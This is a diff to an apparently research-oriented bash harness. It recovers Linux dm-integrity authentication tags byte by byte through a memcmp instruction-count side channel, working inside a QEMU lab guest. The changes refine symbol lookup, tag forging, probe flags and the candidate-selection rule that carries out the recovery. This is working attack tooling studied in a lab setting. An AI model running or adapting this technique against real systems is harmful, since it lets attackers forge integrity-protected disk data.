@@ -6,6 +6,7 @@ SM="$ROOT/build/guest/System.map"
 VMLINUX="$ROOT/build/guest/vmlinux"
 PBFILE="$ROOT/build/guest/phys_base"
 KMAP=0xffffffff80000000
+QEMU_SSH_PORT="${QEMU_SSH_PORT:-2222}"
 _sym_va(){ awk -v s="$1" '$3==s{print $1; exit}' "$SM"; }
 _va2gfn(){ printf '0x%x' $(( (0x$1 - KMAP + PB) >> 12 )); }
 _derive_gfns(){
@@ -15,7 +16,8 @@ _derive_gfns(){
     text=$(_sym_va _text);              [ -n "$text" ] || return 1
     etext=$(_sym_va _etext);            [ -n "$etext" ] || return 1
     dm=$(_sym_va dm_integrity_rw_tag);  [ -n "$dm" ] || return 1
-    mc=$(_sym_va memcmp);               [ -n "$mc" ] || return 1
+    mc=$(_sym_va npfsm_memcmp); [ -n "$mc" ] || mc=$(_sym_va memcmp)
+    [ -n "$mc" ] || return 1; MSYM=$(awk -v a="0x$mc" '$1==a{print $3;exit}' "$SM")
     estart=$(_sym_va __entry_text_start); eend=$(_sym_va __irqentry_text_end)
     RBASE_D=$(_va2gfn "$text")
     RCOUNT_D=$(printf '0x%x' $(( $(( $(_va2gfn "$etext") )) - $(( $(_va2gfn "$text") )) + 1 )))
@@ -27,7 +29,7 @@ _derive_gfns(){
     ret=""
     if [ -r "$VMLINUX" ] && command -v objdump >/dev/null 2>&1; then
         ret=$(objdump -d "$VMLINUX" --start-address="0x$dm" --stop-address=$((0x$dm + 0x8000)) 2>/dev/null \
-              | awk '/call.*<memcmp>/{g=1;next} g{gsub(/:/,"",$1);print $1;exit}')
+              | awk -v s="<${MSYM:-memcmp}>" 'index($0,"call")&&index($0,s){g=1;next} g{gsub(/:/,"",$1);print $1;exit}')
     fi
     [ -n "$ret" ] && ALPHA_D=$(_va2gfn "$ret") || ALPHA_D=$(_va2gfn "$dm")
     return 0
@@ -43,21 +45,31 @@ else
     EBASE="${EBASE:-0x1800}"; ECOUNT="${ECOUNT:-2}"
     echo "tagprobe: WARNING no build/guest/System.map -> using fallback GFNs (may be stale)" >&2
 fi
-TAGBASE=$((0x81000)) TAGSIZE=16
 BASE="$ROOT/build/vm/dmint.raw"
 EXP="$ROOT/build/vm/dmint_exp.raw"
 PROBE="$ROOT/userland/pmc_probe"
 KEY=123456 KEYSIZE=6
+read -r TAGBASE _TAGBYTES < <(python3 -c "
+import sys; sys.path.insert(0, '$ROOT/../../common'); import lab
+g = lab.layout(lab.read_superblock('$BASE')); print(g['initial'] * 512, g['tag'])" 2>/dev/null)
+TAGBASE=${TAGBASE:-$((0x81000))}; TAGSIZE=16
 PROBE_ARGS="--alpha $ALPHA --beta $BETA --r-base $RBASE --r-count $RCOUNT \
 --entry-base $EBASE --entry-count $ECOUNT --expected-ord 0 --release --match-clean \
---max-events 200000 --quiet"
+--a-first --no-entry-np --max-events 200000 --quiet"
 PROFILE_ARGS="--alpha $ALPHA --beta $BETA --r-base $RBASE --r-count $RCOUNT \
---entry-base $EBASE --entry-count $ECOUNT --max-events 200000 --quiet"
+--entry-base $EBASE --entry-count $ECOUNT --a-first --no-entry-np --max-events 200000 --quiet"
 
 die(){ echo "tagprobe: $*" >&2; exit 1; }
 QEMU=""
-find_qemu(){ QEMU=$(pgrep -f '[q]emu-system-x86_64' | head -1); [ -n "$QEMU" ]; }
-kill_guest(){ tools/run.sh guest-stop >/dev/null 2>&1; sudo pkill -9 -f '[q]emu-system-x86_64' 2>/dev/null; sleep 2; }
+find_qemu(){
+    local pid
+    QEMU=""
+    for pid in $(pgrep -f '[q]emu-system-x86_64' 2>/dev/null); do
+        [ -r "/proc/$pid/cmdline" ] && tr '\0' ' ' <"/proc/$pid/cmdline" 2>/dev/null | grep -qF -- "hostfwd=tcp::${QEMU_SSH_PORT}-:22" && { QEMU=$pid; return 0; }
+    done
+    return 1
+}
+kill_guest(){ tools/run.sh guest-stop >/dev/null 2>&1; sudo pkill -9 -f "[q]emu-system-x86_64.*hostfwd=tcp::${QEMU_SSH_PORT}-:22" 2>/dev/null; sleep 2; }
 
 boot_guest(){
     kill_guest
@@ -84,15 +96,17 @@ write_tag(){
 import os,sys
 exp,base,off,tsz = sys.argv[1],sys.argv[2],int(sys.argv[3]),int(sys.argv[4])
 pfx,cpx = sys.argv[5],sys.argv[6]
-with open(base,'rb') as b: b.seek(off); tag=bytearray(b.read(tsz))   # baseline (correct) tag
+with open(base,'rb') as b: b.seek(off); true=bytearray(b.read(tsz)); tag=bytearray(true)
 if cpx!='':
     n=int(cpx,0)
     if not (0<=n<tsz): sys.exit("correct-prefix must be 0..%d"%(tsz-1))
-    tag[n]^=0xff                                # flip byte n -> first mismatch at byte n
+    tag[n]^=0xff
 elif pfx!='':
     pb=[int(x,16)&0xff for x in pfx.replace(',',' ').split()]
     if len(pb)>tsz: sys.exit("prefix is %d bytes, max %d"%(len(pb),tsz))
     for i,v in enumerate(pb): tag[i]=v
+    if os.environ.get('TAGPROBE_COMPLEMENT')=='1':
+        for i in range(len(pb),tsz): tag[i]=true[i]^0xff
 else:
     sys.exit("need --prefix or --correct-prefix")
 with open(exp,'r+b') as f: f.seek(off); f.write(bytes(tag)); f.flush(); os.fsync(f.fileno())
@@ -195,12 +209,15 @@ do_lab(){
     SECTOR=0; CORRECT_PREFIX=""
     export TAGPROBE_NORA=1
     echo "=== lab(N=$Nmax, K=$K): byte-by-byte tag recovery via the memcmp side channel ==="
-    echo "    per position: K candidate bytes (1 correct). correct extends the match => pmc=140;"
-    echo "    a wrong byte mismatches at pos => pmc(pos). The 140 reveals the correct byte."
+    echo "    per position: K candidate bytes (1 correct); the rest of the tag never matches."
+    echo "    The correct byte extends the matching prefix by one: most retired instructions"
+    echo "    (one more byte-tail iteration), except at the 8th byte of a word where the tail"
+    echo "    collapses and the correct byte is the fastest (the period-8 rule of the paper)."
+    export TAGPROBE_COMPLEMENT=1
     local recovered="" pos j c true_byte best bestbyte m line cidx ok=1
     for ((pos=0; pos<Nmax; pos++)); do
         true_byte=$(python3 -c "f=open('$BASE','rb');f.seek($TAGBASE+$pos);print(f.read(1)[0])")
-        cidx=$((pos % K)); best=-1; bestbyte=-1; m=1; line=""
+        cidx=$((pos % K)); best=""; bestbyte=-1; m=1; line=""
         for ((j=0; j<K; j++)); do
             if [ "$j" -eq "$cidx" ]; then c=$true_byte; else c=$(( (true_byte ^ m) & 255 )); m=$((m*2)); fi
             PREFIX="${recovered:+$recovered,}$(printf '0x%02x' "$c")"
@@ -208,7 +225,8 @@ do_lab(){
             reopen_dmint
             local p; p=$(measure_min); [ -z "$p" ] && p=-1
             line="$line $(printf '0x%02x=%s' "$c" "$p")"
-            if [ "$p" -gt "$best" ] 2>/dev/null; then best=$p; bestbyte=$c; fi
+            if [ -z "$best" ] || { [ $((pos % 8)) -ne 7 ] && [ "$p" -gt "$best" ]; } \
+               || { [ $((pos % 8)) -eq 7 ] && [ "$p" -lt "$best" ]; }; then best=$p; bestbyte=$c; fi
         done
         local mark="OK"
         [ "$bestbyte" -ne "$true_byte" ] && { mark="WRONG (true=$(printf 0x%02x "$true_byte"))"; ok=0; }
